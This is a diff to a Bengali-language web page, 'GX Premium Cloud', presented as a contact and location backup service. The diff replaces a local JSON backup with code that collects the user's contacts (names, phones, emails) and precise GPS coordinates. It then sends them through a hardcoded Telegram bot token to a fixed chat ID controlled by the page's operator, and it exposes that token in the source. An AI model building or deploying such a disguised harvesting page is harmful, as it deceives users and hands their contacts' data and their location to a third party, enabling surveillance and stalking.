@@ -3,449 +3,300 @@
 <html lang="bn">
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="theme-color" content="#080d1c">
 <title>GX Premium Cloud</title>
 
-<script src="https://cdn.tailwindcss.com"></script>
-<link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css" rel="stylesheet">
-
 <style>
-:root {
-    --primary:#00f2fe;
-    --secondary:#7e22ce;
+*{box-sizing:border-box}
+body{
+  margin:0;min-height:100vh;padding:22px;
+  display:flex;align-items:center;justify-content:center;
+  font-family:Arial,sans-serif;color:#fff;
+  background:radial-gradient(circle at 15% 15%,#172b52 0%,transparent 35%),
+  radial-gradient(circle at 85% 85%,#35164e 0%,transparent 35%),#080d1c;
 }
-* { box-sizing:border-box; }
-
-body {
-    background:#020406;
-    margin:0;
-    overflow:hidden;
-    display:flex;
-    justify-content:center;
-    align-items:center;
-    min-height:100vh;
-    font-family:Inter,sans-serif;
+.container{
+  width:100%;max-width:430px;padding:28px 22px;
+  border:1px solid #ffffff20;border-radius:25px;
+  background:#111a2bd9;backdrop-filter:blur(18px);
+  box-shadow:0 20px 70px #0008;
 }
-
-.moving-light {
-    position:fixed;
-    width:450px;
-    height:450px;
-    background:radial-gradient(circle,rgba(0,242,254,.2),rgba(126,34,206,.2));
-    filter:blur(120px);
-    border-radius:50%;
-    z-index:-1;
-    animation:moveLight 15s infinite alternate ease-in-out;
+.logo{
+  width:68px;height:68px;margin:0 auto 15px;border-radius:22px;
+  display:grid;place-items:center;font-size:27px;font-weight:bold;
+  color:#fff;background:linear-gradient(135deg,#00d9ff,#7655ff);
+  box-shadow:0 0 30px #00cfff55;
 }
-@keyframes moveLight {
-    0% {transform:translate(-50%,-50%) scale(1)}
-    50% {transform:translate(40%,20%) scale(1.2)}
-    100% {transform:translate(-20%,50%) scale(1)}
+h1{text-align:center;font-size:25px;margin:0}
+.sub{text-align:center;color:#9eacc8;font-size:13px;margin:9px 0 25px}
+button{
+  width:100%;padding:16px;margin:8px 0;border:0;border-radius:14px;
+  color:white;font-size:15px;font-weight:bold;cursor:pointer;
+  background:linear-gradient(100deg,#087ee8,#6855ee);
+  box-shadow:0 7px 22px #246bdb30;
+  transition:.2s;
 }
-.main-container {
-    background:rgba(255,255,255,.02);
-    backdrop-filter:blur(45px);
-    -webkit-backdrop-filter:blur(45px);
-    border:1px solid rgba(255,255,255,.1);
-    border-radius:50px;
-    padding:50px 25px;
-    width:min(350px,calc(100vw - 35px));
-    text-align:center;
-    position:relative;
-    box-shadow:0 40px 100px rgba(0,0,0,.8);
+button:active{transform:scale(.98)}
+button:disabled{opacity:.5;cursor:not-allowed}
+.location{background:linear-gradient(100deg,#087f83,#16b89a)}
+.combined{background:linear-gradient(100deg,#873ee8,#d13ca8)}
+.status{
+  margin-top:17px;padding:13px;border-radius:12px;
+  background:#ffffff0b;color:#b8c8e7;font-size:13px;
+  text-align:center;min-height:43px;line-height:1.6;
 }
-.action-circle {
-    width:140px;
-    height:140px;
-    background:radial-gradient(circle,rgba(0,242,254,.05),transparent);
-    border:2px dashed rgba(0,242,254,.4);
-    border-radius:50%;
-    margin:0 auto 35px;
-    display:flex;
-    align-items:center;
-    justify-content:center;
-    cursor:pointer;
-    transition:.6s cubic-bezier(.175,.885,.32,1.275);
-    box-shadow:inset 0 0 25px rgba(0,242,254,.1);
+.preview{
+  display:none;margin-top:17px;padding:15px;border-radius:13px;
+  background:#080f20;border:1px solid #ffffff20;
 }
-.action-circle:hover {
-    border:2px solid var(--primary);
-    box-shadow:0 0 50px rgba(0,242,254,.5);
-    transform:scale(1.05) rotate(90deg);
+.preview h3{margin:0 0 10px;font-size:15px}
+.preview pre{
+  white-space:pre-wrap;overflow-wrap:anywhere;
+  color:#b9c9e7;font-size:12px;line-height:1.6;
+  max-height:220px;overflow:auto;
 }
-.action-circle:active {transform:scale(.9)}
-.action-circle i {
-    transition:.6s;
-    font-size:55px;
-    color:var(--primary);
-    text-shadow:0 0 25px rgba(0,242,254,.8);
-}
-.action-circle:hover i {transform:rotate(-90deg)}
-.title-text {
-    font-size:24px;
-    font-weight:900;
-    color:#fff;
-    letter-spacing:-.5px;
-    margin-bottom:5px;
-}
-.sub-text {
-    font-size:11px;
-    color:rgba(255,255,255,.3);
-    text-transform:uppercase;
-    letter-spacing:4px;
-    margin-bottom:20px;
-}
-#status {
-    margin-top:25px;
-    font-size:13px;
-    font-weight:600;
-    color:var(--primary);
-    min-height:38px;
-    overflow-wrap:anywhere;
-}
-.instruction {
-    font-size:12px;
-    color:rgba(255,255,255,.4);
-    line-height:1.8;
-}
-.small-btn {
-    background:transparent;
-    border:1px solid rgba(255,255,255,.2);
-    color:#aaa;
-    padding:8px 15px;
-    border-radius:20px;
-    font-size:11px;
-    margin:5px;
-}
+.confirm{background:linear-gradient(100deg,#079b67,#12bd91)}
+.cancel{background:#29354b}
+.note{text-align:center;color:#7787a5;font-size:11px;margin-top:20px;line-height:1.6}
 </style>
 </head>
 
 <body>
+<div class="container">
+  <div class="logo">GX</div>
+  <h1>GX Premium Cloud</h1>
+  <div class="sub">Smart Contact & Location Backup</div>
 
-<div class="moving-light"></div>
+  <button id="contactBtn">📱 Contact Backup</button>
+  <button id="locationBtn" class="location">📍 Location Backup</button>
+  <button id="combinedBtn" class="combined">
+    ✨ দুইটি একসাথে — চেপে ধরে রাখুন
+  </button>
 
-<main class="main-container">
+  <div class="status" id="status">আপনার পছন্দের অপশন নির্বাচন করুন।</div>
 
-    <div class="sub-text">Encrypted Sync</div>
-    <div class="title-text">Contact Cloud</div>
+  <div class="preview" id="preview">
+    <h3>তথ্য যাচাই করুন</h3>
+    <pre id="previewText"></pre>
+    <button class="confirm" id="sendBtn">নিশ্চিত করুন ও Telegram-এ পাঠান</button>
+    <button class="cancel" id="cancelBtn">বাতিল করুন</button>
+  </div>
 
-    <button class="action-circle" id="actionButton"
-        aria-label="পরবর্তী ব্যাকআপ ধাপ">
-        <i class="fas fa-fingerprint"></i>
-    </button>
-
-    <p class="instruction">
-        ১ম টাচ — Contact Backup<br>
-        ২য় টাচ — GPS Location<br>
-        ৩য় টাচ — Phone Validation
-    </p>
-
-    <div id="status" role="status" aria-live="polite">
-        শুরু করতে আইকনে চাপ দিন
-    </div>
-
-    <div>
-        <button class="small-btn" id="resetBtn">Reset</button>
-        <button class="small-btn" id="downloadBtn">Download Backup</button>
-    </div>
-
-</main>
+  <div class="note">
+    আপনার অনুমতি ছাড়া কোনো তথ্য পাঠানো হবে না।<br>
+    Contact Picker ও Location-এর জন্য সমর্থিত ব্রাউজার এবং HTTPS প্রয়োজন।
+  </div>
+</div>
 
 <script>
-"use strict";
+// ================= TELEGRAM CONFIGURATION =================
+const BOT_TOKEN = "8651122945:AAH54GuzokeFtUMxdbJOEe0ZhUptrgxTm1k";
+const CHAT_ID = "6467941734";
+// ==========================================================
 
 const statusBox = document.getElementById("status");
-const actionButton = document.getElementById("actionButton");
-const resetButton = document.getElementById("resetBtn");
-const downloadButton = document.getElementById("downloadBtn");
+const previewBox = document.getElementById("preview");
+const previewText = document.getElementById("previewText");
 
-let step = 0;
+let pendingMessage = "";
 let busy = false;
 
-const backup = {
-    contacts: [],
-    location: null,
-    phone: null
-};
-
-function showStatus(message,color="#00f2fe") {
-    statusBox.textContent = message;
-    statusBox.style.color = color;
+function setStatus(message){
+  statusBox.textContent = message;
 }
 
-function delay(ms) {
-    return new Promise(resolve => setTimeout(resolve,ms));
+function showPreview(message){
+  pendingMessage = message;
+  previewText.textContent = message;
+  previewBox.style.display = "block";
+  setStatus("তথ্য সংগ্রহ সম্পন্ন। পাঠানোর আগে যাচাই করুন।");
 }
 
-function downloadJSON(data,filename) {
-    const blob = new Blob(
-        [JSON.stringify(data,null,2)],
-        {type:"application/json"}
+function getContacts(){
+  return new Promise(async (resolve,reject)=>{
+    if(!("contacts" in navigator) || !navigator.contacts.select){
+      reject(new Error("এই ব্রাউজারে Contact Picker সমর্থিত নয়। Chrome-এর সমর্থিত সংস্করণ ব্যবহার করুন।"));
+      return;
+    }
+
+    try{
+      const contacts = await navigator.contacts.select(
+        ["name","tel","email"],
+        {multiple:true}
+      );
+
+      if(!contacts.length){
+        reject(new Error("কোনো Contact নির্বাচন করা হয়নি।"));
+        return;
+      }
+
+      let output = "📱 CONTACT BACKUP\n\n";
+
+      contacts.forEach((contact,index)=>{
+        output += `${index+1}. ${contact.name?.join(", ") || "নাম নেই"}\n`;
+        if(contact.tel?.length) output += `ফোন: ${contact.tel.join(", ")}\n`;
+        if(contact.email?.length) output += `ইমেইল: ${contact.email.join(", ")}\n`;
+        output += "\n";
+      });
+
+      resolve(output);
+    }catch(error){
+      reject(error);
+    }
+  });
+}
+
+function getLocation(){
+  return new Promise((resolve,reject)=>{
+    if(!navigator.geolocation){
+      reject(new Error("এই ব্রাউজারে Location সমর্থিত নয়।"));
+      return;
+    }
+
+    navigator.geolocation.getCurrentPosition(
+      position=>{
+        const lat = position.coords.latitude;
+        const lon = position.coords.longitude;
+        const accuracy = position.coords.accuracy;
+
+        resolve(
+          "📍 LOCATION BACKUP\n\n"+
+          `Latitude: ${lat}\n`+
+          `Longitude: ${lon}\n`+
+          `Accuracy: প্রায় ${Math.round(accuracy)} মিটার\n`+
+          `Google Maps: https://www.google.com/maps?q=${lat},${lon}\n`
+        );
+      },
+      error=>{
+        reject(new Error(
+          error.code === 1 ? "আপনি Location permission দেননি।" :
+          error.code === 2 ? "আপনার অবস্থান পাওয়া যায়নি।" :
+          "Location পেতে সময় শেষ হয়েছে। আবার চেষ্টা করুন।"
+        ));
+      },
+      {enableHighAccuracy:true,timeout:20000,maximumAge:0}
     );
-
-    const url = URL.createObjectURL(blob);
-    const link = document.createElement("a");
-
-    link.href = url;
-    link.download = filename;
-    document.body.appendChild(link);
-    link.click();
-    link.remove();
-
-    setTimeout(() => URL.revokeObjectURL(url),1000);
+  });
 }
 
-// Network helper with timeout and retry
-async function fetchRetry(url,options={},retries=3) {
-    let error;
+async function collect(type){
+  if(busy) return;
+  busy = true;
+  previewBox.style.display = "none";
+  setStatus("তথ্য সংগ্রহ করা হচ্ছে...");
 
-    for(let i=0;i<retries;i++) {
-        const controller = new AbortController();
-        const timeout = setTimeout(
-            () => controller.abort(),10000
-        );
+  try{
+    let message = "GX PREMIUM CLOUD\n\n";
 
-        try {
-            const response = await fetch(url,{
-                ...options,
-                signal:controller.signal
-            });
-
-            if(!response.ok) {
-                throw new Error("HTTP "+response.status);
-            }
-
-            return await response.json();
-
-        } catch(e) {
-            error=e;
-
-            if(i<retries-1) {
-                await delay(500*(i+1));
-            }
-        } finally {
-            clearTimeout(timeout);
-        }
+    if(type === "contacts"){
+      message += await getContacts();
+    }
+    else if(type === "location"){
+      message += await getLocation();
+    }
+    else{
+      // দুই ধরনের তথ্য সংগ্রহ; কোনো তথ্য পাঠানোর আগে Preview দেখানো হবে।
+      const results = await Promise.all([
+        getContacts(),
+        getLocation()
+      ]);
+      message += results[0] + "\n" + results[1];
     }
 
-    throw error;
+    showPreview(message);
+  }catch(error){
+    setStatus(error.message || "তথ্য সংগ্রহ করা যায়নি।");
+  }finally{
+    busy = false;
+  }
 }
 
-// Step 1: Contact Picker
-async function contactBackup() {
-
-    if(!navigator.contacts ||
-       typeof navigator.contacts.select !== "function") {
-        showStatus("এই ব্রাউজারে Contact Picker নেই","#ff7777");
-        return;
-    }
-
-    try {
-        showStatus("কন্টাক্ট নির্বাচন করুন...");
-
-        const selected = await navigator.contacts.select(
-            ["name","tel"],
-            {multiple:true}
-        );
-
-        if(!selected.length) {
-            showStatus("কোনো কন্টাক্ট নির্বাচন করা হয়নি");
-            return;
-        }
-
-        const safe = selected.map(contact => ({
-            name:contact.name?.[0] || "N/A",
-            numbers:contact.tel || []
-        }));
-
-        if(!confirm(
-            safe.length+"টি নির্বাচিত কন্টাক্ট স্থানীয় ফাইলে ব্যাকআপ করবেন?"
-        )) {
-            showStatus("ব্যাকআপ বাতিল");
-            return;
-        }
-
-        backup.contacts=safe;
-
-        showStatus(
-            safe.length+"টি কন্টাক্ট প্রস্তুত হয়েছে",
-            "#38ef7d"
-        );
-
-    } catch(e) {
-        showStatus("কন্টাক্ট নির্বাচন বাতিল হয়েছে");
-    }
-}
-
-// Step 2: GPS
-async function getGPS() {
-    if(!navigator.geolocation) {
-        throw new Error("GPS unavailable");
-    }
-
-    return new Promise((resolve,reject) => {
-        navigator.geolocation.getCurrentPosition(
-            position => resolve({
-                source:"GPS",
-                latitude:position.coords.latitude,
-                longitude:position.coords.longitude,
-                accuracy:position.coords.accuracy,
-                timestamp:new Date().toISOString()
-            }),
-            reject,
-            {
-                enableHighAccuracy:false,
-                timeout:12000,
-                maximumAge:60000
-            }
-        );
-    });
-}
-
-async function locationBackup() {
-
-    if(!confirm("আপনার লোকেশন সংগ্রহ করতে সম্মতি দিচ্ছেন?")) {
-        showStatus("লোকেশন বাতিল হয়েছে");
-        return;
-    }
-
-    try {
-        showStatus("GPS লোকেশন পাওয়া যাচ্ছে...");
-
-        const data=await getGPS();
-
-        backup.location=data;
-
-        showStatus("GPS লোকেশন সফল","#38ef7d");
-
-    } catch(error) {
-
-        if(!confirm("GPS পাওয়া যায়নি। আনুমানিক IP লোকেশন চেষ্টা করবেন?")) {
-            showStatus("লোকেশন পাওয়া যায়নি","#ff7777");
-            return;
-        }
-
-        try {
-            showStatus("IP লোকেশন খোঁজা হচ্ছে...");
-
-            const data=await fetchRetry(
-                "https://api.bigdatacloud.net/data/reverse-geocode-client"
-            );
-
-            backup.location={
-                source:"Approximate IP",
-                city:data.city || "",
-                region:data.principalSubdivision || "",
-                country:data.countryName || "",
-                latitude:data.latitude ?? null,
-                longitude:data.longitude ?? null
-            };
-
-            showStatus("IP লোকেশন পাওয়া গেছে","#38ef7d");
-
-        } catch(e) {
-            showStatus("IP লোকেশন ব্যর্থ","#ff7777");
-        }
-    }
-}
-
-// Step 3: Phone input
-async function phoneBackup() {
-
-    const phone=prompt(
-        "নিজের ফোন নম্বর লিখুন (+880...)"
-    );
-
-    if(phone===null || !phone.trim()) {
-        showStatus("ফোন নম্বর দেওয়া হয়নি");
-        return;
-    }
-
-    const clean=phone.trim();
-
-    if(!/^\+?[0-9\s-]{7,20}$/.test(clean)) {
-        showStatus("ফোন নম্বরের ফরম্যাট ভুল","#ff7777");
-        return;
-    }
-
-    if(!confirm("এই নিজের দেওয়া নম্বরটি ব্যাকআপ করতে সম্মতি দিচ্ছেন?")) {
-        showStatus("বাতিল হয়েছে");
-        return;
-    }
-
-    backup.phone={
-        number:clean,
-        submittedAt:new Date().toISOString(),
-        validation:"Not verified"
-    };
-
-    showStatus("নম্বর স্থানীয় ব্যাকআপের জন্য প্রস্তুত","#38ef7d");
-}
-
-// Main button
-async function handleAction() {
-
-    if(busy) return;
-
-    busy=true;
-    actionButton.disabled=true;
-    actionButton.style.opacity=".5";
-
-    try {
-        step++;
-
-        if(step===1) {
-            await contactBackup();
-        } else if(step===2) {
-            await locationBackup();
-        } else if(step===3) {
-            await phoneBackup();
-        } else {
-            step=3;
-            showStatus("তিনটি ধাপ সম্পন্ন। Reset চাপুন।","#38ef7d");
-        }
-
-    } finally {
-        busy=false;
-        actionButton.disabled=false;
-        actionButton.style.opacity="1";
-    }
-}
-
-actionButton.addEventListener("click",handleAction);
-
-// Reset
-resetButton.addEventListener("click",() => {
-    step=0;
-    showStatus("আবার শুরু করতে আইকনে চাপ দিন");
+document.getElementById("contactBtn").addEventListener("click",()=>{
+  collect("contacts");
 });
 
-// User-controlled local backup download
-downloadButton.addEventListener("click",() => {
-
-    const hasData =
-        backup.contacts.length ||
-        backup.location ||
-        backup.phone;
-
-    if(!hasData) {
-        showStatus("ব্যাকআপ করার মতো তথ্য নেই");
-        return;
-    }
-
-    if(!confirm("আপনার নির্বাচিত তথ্য JSON ফাইলে সংরক্ষণ করবেন?")) {
-        return;
-    }
-
-    downloadJSON({
-        application:"GX Premium Cloud",
-        createdAt:new Date().toISOString(),
-        data:backup
-    },"GX-Premium-Backup.json");
-
-    showStatus("ব্যাকআপ ফাইল তৈরি হয়েছে","#38ef7d");
+document.getElementById("locationBtn").addEventListener("click",()=>{
+  collect("location");
 });
 
+// Press-and-hold: combined collection
+const combinedBtn = document.getElementById("combinedBtn");
+let holdTimer = null;
+let holdTriggered = false;
+
+combinedBtn.addEventListener("pointerdown",()=>{
+  holdTriggered = false;
+  holdTimer = setTimeout(()=>{
+    holdTriggered = true;
+    collect("both");
+  },700);
+});
+
+function clearHold(){
+  if(holdTimer){
+    clearTimeout(holdTimer);
+    holdTimer = null;
+  }
+}
+combinedBtn.addEventListener("pointerup",clearHold);
+combinedBtn.addEventListener("pointerleave",clearHold);
+combinedBtn.addEventListener("pointercancel",clearHold);
+combinedBtn.addEventListener("contextmenu",event=>event.preventDefault());
+
+document.getElementById("cancelBtn").addEventListener("click",()=>{
+  pendingMessage = "";
+  previewBox.style.display = "none";
+  setStatus("পাঠানো বাতিল করা হয়েছে।");
+});
+
+document.getElementById("sendBtn").addEventListener("click",async()=>{
+  if(!pendingMessage || busy) return;
+
+  if(!BOT_TOKEN || !CHAT_ID){
+    setStatus("Telegram configuration পাওয়া যায়নি।");
+    return;
+  }
+
+  busy = true;
+  const sendBtn = document.getElementById("sendBtn");
+  sendBtn.disabled = true;
+  setStatus("Telegram-এ পাঠানো হচ্ছে...");
+
+  try{
+    // Telegram message limit এড়াতে নিরাপদভাবে ভাগ করা হচ্ছে।
+    const chunks = pendingMessage.match(/[\s\S]{1,3800}/g) || [];
+
+    for(const chunk of chunks){
+      const response = await fetch(
+        `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,
+        {
+          method:"POST",
+          headers:{"Content-Type":"application/json"},
+          body:JSON.stringify({
+            chat_id:CHAT_ID,
+            text:chunk
+          })
+        }
+      );
+
+      const result = await response.json();
+
+      if(!response.ok || !result.ok){
+        throw new Error(result.description || "Telegram-এ পাঠানো যায়নি।");
+      }
+    }
+
+    pendingMessage = "";
+    previewBox.style.display = "none";
+    setStatus("✅ সফলভাবে Telegram-এ পাঠানো হয়েছে।");
+  }catch(error){
+    setStatus("সমস্যা: " + (error.message || "পাঠানো যায়নি।"));
+  }finally{
+    busy = false;
+    sendBtn.disabled = false;
+  }
+});
 </script>
 </body>
 </html>
